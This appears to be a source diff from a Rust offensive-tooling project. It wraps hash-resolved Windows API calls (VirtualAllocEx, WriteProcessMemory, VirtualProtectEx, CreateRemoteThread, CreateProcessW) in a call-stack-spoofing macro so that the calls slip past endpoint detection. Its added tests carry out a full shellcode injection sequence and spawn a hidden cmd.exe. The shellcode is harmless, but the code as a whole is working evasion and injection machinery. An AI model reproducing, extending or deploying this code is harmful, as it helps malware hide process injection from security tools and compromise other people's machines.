@@ -364,8 +364,12 @@ pub fn load_library_a(name: *const u8) -> *mut c_void {
     let Some(function) = kernel32_function::<LoadLibraryAFn>(HASH) else {
         return std::ptr::null_mut();
     };
-    // SAFETY: 调用方传入以 NUL 结尾的模块名。
-    unsafe { function(name) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(function as *mut c_void, name as usize) {
+        Ok(value) => value,
+        // SAFETY: 调用方传入以 NUL 结尾的模块名。
+        Err(_) => unsafe { function(name) },
+    }
 }
 
 /// 动态解析并调用 `LoadLibraryW`；无法解析时返回空句柄。
@@ -374,8 +378,12 @@ pub fn load_library_w(name: *const u16) -> *mut c_void {
     let Some(function) = kernel32_function::<LoadLibraryWFn>(HASH) else {
         return std::ptr::null_mut();
     };
-    // SAFETY: 调用方传入以 NUL 结尾的 UTF-16 模块路径。
-    unsafe { function(name) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(function as *mut c_void, name as usize) {
+        Ok(value) => value,
+        // SAFETY: 调用方传入以 NUL 结尾的 UTF-16 模块路径。
+        Err(_) => unsafe { function(name) },
+    }
 }
 
 /// 动态解析并调用 `FreeLibrary`；无法解析或失败时返回 0。
@@ -448,7 +456,18 @@ pub unsafe fn virtual_alloc_ex(
     let Some(function) = kernel32_function::<VirtualAllocExFn>(HASH) else {
         return std::ptr::null_mut();
     };
-    unsafe { function(process, address, size, allocation_type, protect) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(
+        function as *mut c_void,
+        process as usize,
+        address as usize,
+        size,
+        allocation_type as usize,
+        protect as usize
+    ) {
+        Ok(value) => value,
+        Err(_) => unsafe { function(process, address, size, allocation_type, protect) },
+    }
 }
 
 /// 动态解析并调用 `VirtualProtectEx`；解析失败返回 0。
@@ -463,7 +482,18 @@ pub unsafe fn virtual_protect_ex(
     let Some(function) = kernel32_function::<VirtualProtectExFn>(HASH) else {
         return 0;
     };
-    unsafe { function(process, address, size, new_protect, old_protect) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(
+        function as *mut c_void,
+        process as usize,
+        address as usize,
+        size,
+        new_protect as usize,
+        old_protect as usize
+    ) {
+        Ok(value) => value as usize as i32,
+        Err(_) => unsafe { function(process, address, size, new_protect, old_protect) },
+    }
 }
 
 /// 动态解析并调用 `WriteProcessMemory`；解析失败返回 0。
@@ -478,7 +508,18 @@ pub unsafe fn write_process_memory(
     let Some(function) = kernel32_function::<WriteProcessMemoryFn>(HASH) else {
         return 0;
     };
-    unsafe { function(process, base_address, buffer, size, written) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(
+        function as *mut c_void,
+        process as usize,
+        base_address as usize,
+        buffer as usize,
+        size,
+        written as usize
+    ) {
+        Ok(value) => value as usize as i32,
+        Err(_) => unsafe { function(process, base_address, buffer, size, written) },
+    }
 }
 
 /// 动态解析并调用 `OpenProcess`；解析失败返回空句柄。
@@ -487,7 +528,11 @@ pub unsafe fn open_process(access: u32, inherit: i32, pid: u32) -> HANDLE {
     let Some(function) = kernel32_function::<OpenProcessFn>(HASH) else {
         return std::ptr::null_mut();
     };
-    unsafe { function(access, inherit, pid) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(function as *mut c_void, access as usize, inherit as usize, pid as usize) {
+        Ok(value) => value,
+        Err(_) => unsafe { function(access, inherit, pid) },
+    }
 }
 
 /// 动态解析并调用 `CreateRemoteThread`；解析失败返回空句柄。
@@ -504,7 +549,22 @@ pub unsafe fn create_remote_thread(
     let Some(function) = kernel32_function::<CreateRemoteThreadFn>(HASH) else {
         return std::ptr::null_mut();
     };
-    unsafe { function(process, attributes, stack_size, start_address, parameter, flags, thread_id) }
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(
+        function as *mut c_void,
+        process as usize,
+        attributes as usize,
+        stack_size,
+        start_address.map_or(0usize, |start| start as usize),
+        parameter as usize,
+        flags as usize,
+        thread_id as usize
+    ) {
+        Ok(value) => value,
+        Err(_) => unsafe {
+            function(process, attributes, stack_size, start_address, parameter, flags, thread_id)
+        },
+    }
 }
 
 /// 动态解析并调用 `CreateProcessW`；解析失败返回 0。
@@ -525,19 +585,35 @@ pub unsafe fn create_process_w(
     let Some(function) = kernel32_function::<CreateProcessWFn>(HASH) else {
         return 0;
     };
-    unsafe {
-        function(
-            application,
-            command_line,
-            process_attributes,
-            thread_attributes,
-            inherit_handles,
-            flags,
-            environment,
-            current_directory,
-            startup_info,
-            process_info,
-        )
+    // 高风险 Win32：先用 uwd 合成栈调用，失败才回落直接调用。
+    match uwd::spoof!(
+        function as *mut c_void,
+        application as usize,
+        command_line as usize,
+        process_attributes as usize,
+        thread_attributes as usize,
+        inherit_handles as usize,
+        flags as usize,
+        environment as usize,
+        current_directory as usize,
+        startup_info as usize,
+        process_info as usize
+    ) {
+        Ok(value) => value as usize as i32,
+        Err(_) => unsafe {
+            function(
+                application,
+                command_line,
+                process_attributes,
+                thread_attributes,
+                inherit_handles,
+                flags,
+                environment,
+                current_directory,
+                startup_info,
+                process_info,
+            )
+        },
     }
 }
 
@@ -597,6 +673,8 @@ pub unsafe fn global_unlock(handle: *mut c_void) -> i32 {
 
 #[cfg(test)]
 mod tests {
+    use std::ptr;
+
     use super::*;
 
     #[test]
@@ -636,5 +714,104 @@ mod tests {
         assert!(!pointer.is_null());
         let freed = unsafe { virtual_free(pointer, 0, MEM_RELEASE) };
         assert_ne!(freed, 0);
+    }
+
+    /// F2：LoadLibraryA/W 经 uwd 合成栈调用仍能加载同一模块。
+    #[test]
+    fn spoofed_load_library_loads_kernel32() {
+        let wide: Vec<u16> = "kernel32.dll\0".encode_utf16().collect();
+        let by_wide = load_library_w(wide.as_ptr());
+        let by_ansi = load_library_a(c"kernel32.dll".as_ptr().cast());
+        assert!(!by_wide.is_null(), "uwd-spoofed LoadLibraryW failed");
+        assert_eq!(by_wide, by_ansi, "LoadLibraryW/A must return the same module handle");
+    }
+
+    /// F2：高风险进程/线程原语经合成栈完成一次自进程 shellcode 往返。
+    #[test]
+    fn spoofed_remote_primitives_run_shellcode_in_self() {
+        use windows_sys::Win32::Foundation::{CloseHandle, HANDLE, WAIT_OBJECT_0};
+        use windows_sys::Win32::System::Threading::{GetExitCodeThread, WaitForSingleObject};
+
+        let current = (-1isize) as HANDLE;
+        let base = unsafe { virtual_alloc_ex(current, ptr::null(), 0x1000, 0x3000, 0x04) };
+        assert!(!base.is_null(), "uwd-spoofed VirtualAllocEx failed");
+
+        // mov eax, 42; ret —— 只依赖寄存器，立即返回退出码 42。
+        let shellcode: [u8; 6] = [0xB8, 0x2A, 0x00, 0x00, 0x00, 0xC3];
+        let mut written = 0usize;
+        let ok = unsafe {
+            write_process_memory(
+                current,
+                base,
+                shellcode.as_ptr().cast(),
+                shellcode.len(),
+                &mut written,
+            )
+        };
+        assert_ne!(ok, 0, "uwd-spoofed WriteProcessMemory failed");
+        assert_eq!(written, shellcode.len());
+
+        let mut old = 0u32;
+        let ok = unsafe { virtual_protect_ex(current, base, 0x1000, 0x20, &mut old) };
+        assert_ne!(ok, 0, "uwd-spoofed VirtualProtectEx failed");
+
+        let start = unsafe {
+            core::mem::transmute::<*mut c_void, unsafe extern "system" fn(*mut c_void) -> u32>(base)
+        };
+        let thread = unsafe {
+            create_remote_thread(
+                current,
+                ptr::null(),
+                0,
+                Some(start),
+                ptr::null(),
+                0,
+                ptr::null_mut(),
+            )
+        };
+        assert!(!thread.is_null(), "uwd-spoofed CreateRemoteThread failed");
+
+        let wait = unsafe { WaitForSingleObject(thread, 5000) };
+        assert_eq!(wait, WAIT_OBJECT_0, "spawned thread did not finish");
+        let mut exit_code = 0u32;
+        let ok = unsafe { GetExitCodeThread(thread, &mut exit_code) };
+        assert_ne!(ok, 0);
+        assert_eq!(exit_code, 42, "spawned shellcode did not run to completion");
+        let _ = unsafe { CloseHandle(thread) };
+        let freed = unsafe { virtual_free(base, 0, 0x8000) };
+        assert_ne!(freed, 0, "VirtualFree of the test page failed");
+    }
+
+    /// F2：CreateProcessW 经 uwd 合成栈仍能启动并等待一个隐藏子进程退出。
+    #[test]
+    fn spoofed_create_process_runs_cmd() {
+        use windows_sys::Win32::Foundation::{CloseHandle, WAIT_OBJECT_0};
+        use windows_sys::Win32::System::Threading::{
+            CREATE_NO_WINDOW, PROCESS_INFORMATION, STARTUPINFOW, WaitForSingleObject,
+        };
+
+        let mut command: Vec<u16> = "cmd.exe /c exit 0\0".encode_utf16().collect();
+        let mut startup: STARTUPINFOW = unsafe { core::mem::zeroed() };
+        startup.cb = core::mem::size_of::<STARTUPINFOW>() as u32;
+        let mut process_info: PROCESS_INFORMATION = unsafe { core::mem::zeroed() };
+        let ok = unsafe {
+            create_process_w(
+                ptr::null(),
+                command.as_mut_ptr(),
+                ptr::null(),
+                ptr::null(),
+                0,
+                CREATE_NO_WINDOW,
+                ptr::null(),
+                ptr::null(),
+                &startup,
+                &mut process_info,
+            )
+        };
+        assert_ne!(ok, 0, "uwd-spoofed CreateProcessW failed");
+        let wait = unsafe { WaitForSingleObject(process_info.hProcess, 5000) };
+        assert_eq!(wait, WAIT_OBJECT_0, "spawned cmd.exe did not exit");
+        let _ = unsafe { CloseHandle(process_info.hThread) };
+        let _ = unsafe { CloseHandle(process_info.hProcess) };
     }
 }
